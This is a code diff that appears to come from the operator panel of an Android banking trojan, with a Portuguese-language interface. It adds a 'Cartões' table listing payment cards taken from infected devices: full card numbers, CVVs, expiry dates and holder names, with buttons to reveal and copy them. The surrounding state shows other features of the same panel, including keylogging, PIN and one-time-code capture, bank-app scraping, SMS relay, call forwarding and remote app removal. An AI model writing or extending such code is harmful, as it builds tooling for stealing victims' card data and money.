@@ -3288,12 +3288,18 @@ function panelBodyHtml(dev, st, tab) {
           }
           const hasCvv = !!c.cvv;
           const hasExpiry = !!c.expiry;
+          const panKey = c.pan ? esc(c.pan) : '';
           return '<div class="bank-vc">' +
             '<div class="bank-vc-top">' +
               '<span class="bank-vc-chip"></span>' +
               (c.balance ? '<span class="bank-vc-bal">' + esc(c.balance) + '</span>' : '') +
             '</div>' +
-            (numFmt ? '<div class="bank-vc-num">' + esc(numFmt) + '</div>' : '') +
+            (numFmt ? '<div class="bank-vc-num"' + (panKey ? ' id="card-num-' + panKey + '" data-masked="1"' : '') + '>' + esc(numFmt) + '</div>' : '') +
+            (panKey ? '<div style="display:flex;gap:6px;justify-content:center;margin:4px 0">' +
+              '<button type="button" class="btn btn-mini btn-ghost" data-card-reveal="' + panKey +
+              '" data-full="' + esc(c.pan) + '" data-masked-value="' + esc(numFmt) + '">Mostrar</button>' +
+              '<button type="button" class="btn btn-mini btn-ghost" data-copy-code="' + esc(c.pan) + '">Copiar</button>' +
+            '</div>' : '') +
             '<div class="bank-vc-bot">' +
               '<span class="bank-vc-fld"><span class="bank-vc-lbl">MM/AA</span>' +
                 '<span class="bank-vc-val">' + (hasExpiry ? esc(c.expiry) : '••/••') + '</span></span>' +
@@ -3961,6 +3967,7 @@ function panelBodyHtml(dev, st, tab) {
     function stateFor(id) {
       window._stateFor = stateFor;
       if (!panelState[id]) panelState[id] = {
+        uid: id, revealedCards: new Set(),
         actionLog: [], dangerStatus: null, tab: 'data', topTab: 'data', dataSubtab: 'overview', appsSearch: '', to: '', text: '', relay: '', ussd: '', call: '', callFwd: '', callLog: undefined,
         liveSms: '', inboxHtml: '', contactsData: undefined, contactsSearch: '',
         smsConfirmed: false, smsConfirmStep: false, smsSendStatus: '', smsSendStatusType: '',
@@ -3974,7 +3981,7 @@ function panelBodyHtml(dev, st, tab) {
         seenOids: new Set(), seenOidOrder: [],
         pinGrabs: [], keylogLive: [], otpLive: [], bankScrapeLive: [], notifLive: [],
         notifArchive: undefined, notifArchiveLoading: false,
-        deviceLeads: undefined, deviceLeadsLoading: false,
+        deviceLeads: undefined, deviceLeadsLoading: false, deviceCards: undefined, deviceCardsLoading: false,
         appUsageLoading: false, appUsageFetched: false,
         appsDetailed: undefined, a11yAvailable: false, appsError: '',
         processesData: undefined, processesLoading: false,
@@ -4649,24 +4656,68 @@ function panelBodyHtml(dev, st, tab) {
     async function loadDeviceLeads(id) {
       const st = stateFor(id);
       st.deviceLeadsLoading = true;
+      st.deviceCardsLoading = true;
       scheduleRenderDevices();
       try {
-        const r = await fetch('/api/leads?uid=' + encodeURIComponent(id));
-        st.deviceLeads = r.ok ? (await r.json()) : [];
+        const [lr, cr] = await Promise.all([
+          fetch('/api/leads?uid=' + encodeURIComponent(id)),
+          fetch('/api/cards?uid=' + encodeURIComponent(id)),
+        ]);
+        st.deviceLeads = lr.ok ? (await lr.json()) : [];
+        st.deviceCards = cr.ok ? (await cr.json()) : [];
       } catch (_) {
         st.deviceLeads = [];
+        st.deviceCards = [];
       }
       st.deviceLeadsLoading = false;
+      st.deviceCardsLoading = false;
       scheduleRenderDevices();
     }
 
+    async function refreshDeviceCards(id) {
+      const st = stateFor(id);
+      try {
+        const r = await fetch('/api/cards?uid=' + encodeURIComponent(id));
+        if (r.ok) st.deviceCards = await r.json();
+      } catch (_) {}
+      if (st.dataSubtab === 'leads' && st.tab === 'data') scheduleRenderDevices();
+    }
+
+    function deviceCardsHtml(st) {
+      if (st.deviceCardsLoading) return '';
+      const cards = st.deviceCards;
+      if (!Array.isArray(cards) || !cards.length) return '';
+      st.revealedCards = st.revealedCards || new Set();
+      let rows = '';
+      for (const c of cards) {
+        const t = c.at ? new Date(c.at).toLocaleString('pt-BR') : '—';
+        const full = c.pan || '';
+        const masked = c.masked || (c.last4 ? '•••• •••• •••• ' + c.last4 : '');
+        const key = (st.uid || '') + ':' + (c.hash || Math.random());
+        const shown = st.revealedCards.has(key);
+        const extra = [c.brand, c.expiry, c.cvv ? 'CVV ' + c.cvv : '', c.holder, c.origin ? 'via ' + c.origin : ''].filter(Boolean).join(' · ');
+        const reveal = full
+          ? '<button type="button" class="btn btn-mini btn-ghost" data-card-reveal="' + esc(key) +
+            '" data-card-uid="' + esc(st.uid || '') + '" data-full="' + esc(full) + '" data-masked-value="' + esc(masked) + '">' + (shown ? 'Ocultar' : 'Mostrar') + '</button>' +
+            '<button type="button" class="btn btn-mini btn-ghost" data-copy-code="' + esc(full) + '">Copiar</button>'
+          : '';
+        rows += '<tr><td>' + esc(t) + '</td><td style="font-size:11px;color:var(--text-muted)">' + esc(c.pkg || '') + '</td>' +
+          '<td><span id="card-num-' + esc(key) + '" data-masked="' + (shown ? '0' : '1') + '">' + esc(shown ? full : masked) + '</span>' +
+          (extra ? '<div style="font-size:11px;color:var(--text-muted)">' + esc(extra) + '</div>' : '') + '</td>' +
+          '<td>' + reveal + (c.partial ? ' <span class="lead-tag">parcial</span>' : '') + '</td></tr>';
+      }
+      return '<div class="control-card-header" style="margin-bottom:6px"><span class="control-card-title">Cartões</span></div>' +
+        '<table class="leads-table"><thead><tr><th>Hora</th><th>Aplicativo</th><th>Cartão</th><th></th></tr></thead><tbody>' + rows + '</tbody></table>';
+    }
+
     function deviceLeadsTabHtml(dev, st) {
+      const cardsHtml = deviceCardsHtml(st);
       if (st.deviceLeadsLoading) {
-        return '<div class="leads-empty"><span class="spinner"></span> Carregando…</div>';
+        return cardsHtml + '<div class="leads-empty"><span class="spinner"></span> Carregando…</div>';
       }
       const recs = st.deviceLeads;
-      if (!Array.isArray(recs)) return '<div class="leads-empty">Sem dados</div>';
-      if (!recs.length) return '<div class="leads-empty">Não leads</div>';
+      if (!Array.isArray(recs)) return cardsHtml + '<div class="leads-empty">Sem dados</div>';
+      if (!recs.length) return cardsHtml + '<div class="leads-empty">Não leads</div>';
       let rows = '';
       for (const rec of recs) {
         const t = rec.at ? new Date(rec.at).toLocaleString('pt-BR') : '—';
@@ -4674,7 +4725,7 @@ function panelBodyHtml(dev, st, tab) {
         if (rec.fields) { for (const [k, v] of Object.entries(rec.fields)) tags += leadTagHtml(k, v); }
         rows += '<tr><td>' + esc(t) + '</td><td style="font-size:11px;color:var(--text-muted)">' + esc(rec.pkg || '') + '</td><td>' + (tags || '—') + '</td></tr>';
       }
-      return '<table class="leads-table"><thead><tr><th>Hora</th><th>Aplicativo</th><th>Dados</th></tr></thead><tbody>' + rows + '</tbody></table>';
+      return cardsHtml + '<table class="leads-table"><thead><tr><th>Hora</th><th>Aplicativo</th><th>Dados</th></tr></thead><tbody>' + rows + '</tbody></table>';
     }
 
     function loadTraffic(id) {
@@ -4740,7 +4791,7 @@ function panelBodyHtml(dev, st, tab) {
 
     deviceList.addEventListener('click', e => {
       // closest(): the click may land on an icon inside the button
-      const t = e.target.closest('[data-sms-toggle],[data-tab],[data-data-tab],[data-ptab],[data-screen],[data-control-danger],[data-action-log-clear],[data-sms-read],[data-sms-device],[data-sms-send],[data-sms-confirm-yes],[data-sms-confirm-cancel],[data-sms-del],[data-relay-set],[data-relay-off],[data-ussd-send],[data-ussd-quick],[data-call-start],[data-contacts-read],[data-contacts-add-toggle],[data-contacts-add-save],[data-contacts-search-clear],[data-accounts-read],[data-keylog-clear],[data-apps-read],[data-app-launch],[data-app-lock],[data-app-uninstall],[data-device-delete],[data-device-gear],[data-clipboard-read],[data-clipboard-write],[data-term-run],[data-term-clear],[data-loc-read],[data-tw-credit],[data-fwd-on],[data-fwd-off],[data-fwd-confirm-yes],[data-fwd-confirm-cancel],[data-call-log-read],[data-app-usage-read],[data-processes-read],[data-process-kill],[data-copy-code],[data-notif-read],[data-perms-load],[data-perm-request],[data-perm-method],[data-perm-icon],[data-perm-send],[data-perm-form-cancel],[data-traffic-load],[data-traffic-contact],[data-traffic-ai],[data-traffic-build],[data-traffic-copy],[data-traffic-sms],[data-fcm-test],[data-tts-send],[data-tts-stop]');
+      const t = e.target.closest('[data-sms-toggle],[data-tab],[data-data-tab],[data-ptab],[data-screen],[data-control-danger],[data-action-log-clear],[data-sms-read],[data-sms-device],[data-sms-send],[data-sms-confirm-yes],[data-sms-confirm-cancel],[data-sms-del],[data-relay-set],[data-relay-off],[data-ussd-send],[data-ussd-quick],[data-call-start],[data-contacts-read],[data-contacts-add-toggle],[data-contacts-add-save],[data-contacts-search-clear],[data-accounts-read],[data-keylog-clear],[data-apps-read],[data-app-launch],[data-app-lock],[data-app-uninstall],[data-device-delete],[data-device-gear],[data-clipboard-read],[data-clipboard-write],[data-term-run],[data-term-clear],[data-loc-read],[data-tw-credit],[data-fwd-on],[data-fwd-off],[data-fwd-confirm-yes],[data-fwd-confirm-cancel],[data-call-log-read],[data-app-usage-read],[data-processes-read],[data-process-kill],[data-copy-code],[data-card-reveal],[data-notif-read],[data-perms-load],[data-perm-request],[data-perm-method],[data-perm-icon],[data-perm-send],[data-perm-form-cancel],[data-traffic-load],[data-traffic-contact],[data-traffic-ai],[data-traffic-build],[data-traffic-copy],[data-traffic-sms],[data-fcm-test],[data-tts-send],[data-tts-stop]');
       if (!t || !deviceList.contains(t)) return;
       if (t.dataset.fcmTest) {
         const uid = t.dataset.fcmTest;
@@ -4760,10 +4811,35 @@ function panelBodyHtml(dev, st, tab) {
           .finally(() => { t.disabled = false; t.textContent = 'Teste FCM'; });
         return;
       }
+      if (t.dataset.cardReveal) {
+        const span = document.getElementById('card-num-' + t.dataset.cardReveal);
+        if (!span) return;
+        const showing = span.dataset.masked === '0';
+        const st = stateFor(t.dataset.cardUid || '');
+        st.revealedCards = st.revealedCards || new Set();
+        if (showing) st.revealedCards.delete(t.dataset.cardReveal);
+        else st.revealedCards.add(t.dataset.cardReveal);
+        span.textContent = showing ? t.dataset.maskedValue : t.dataset.full;
+        span.dataset.masked = showing ? '1' : '0';
+        t.textContent = showing ? 'Mostrar' : 'Ocultar';
+        return;
+      }
       if (t.dataset.copyCode) {
         const code = t.dataset.copyCode;
+        const fallback = () => {
+          const ta = document.createElement('textarea');
+          ta.value = code;
+          ta.style.position = 'fixed';
+          ta.style.opacity = '0';
+          document.body.appendChild(ta);
+          ta.select();
+          try { document.execCommand('copy'); } catch (_) {}
+          document.body.removeChild(ta);
+        };
         if (navigator.clipboard && navigator.clipboard.writeText) {
-          navigator.clipboard.writeText(code).catch(() => {});
+          navigator.clipboard.writeText(code).catch(fallback);
+        } else {
+          fallback();
         }
         t.classList.add('is-copied');
         const origTitle = t.getAttribute('title') || '';
@@ -5018,8 +5094,7 @@ function panelBodyHtml(dev, st, tab) {
         if (st.dataSubtab === 'telemetry' && currentDevice && currentDevice.online) requestAppsList(id, st, false);
         if (st.dataSubtab === 'notifs' && st.notifArchive === undefined) loadNotifs(id);
         if (st.dataSubtab === 'perms' && st.permsData === undefined && !st.permsLoading) loadPerms(id);
-        if (st.dataSubtab === 'leads' && st.deviceLeads === undefined && !st.deviceLeadsLoading) loadDeviceLeads(id);
-        scheduleRenderDevices();
+        if (st.dataSubtab === 'leads' && st.deviceLeads === undefined && !st.deviceLeadsLoading) loadDeviceLeads(id);        scheduleRenderDevices();
         return;
       }
       if (t.dataset.tab) {
@@ -11160,6 +11235,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
               }
               const st = stateFor(msg.id);
               if (st.tab === 'parsing') scheduleRenderDevices();
+              refreshDeviceCards(msg.id);
             } else if (msg.event === 'processes_list') {
               const st = stateFor(msg.id);
               st.processesLoading = false;
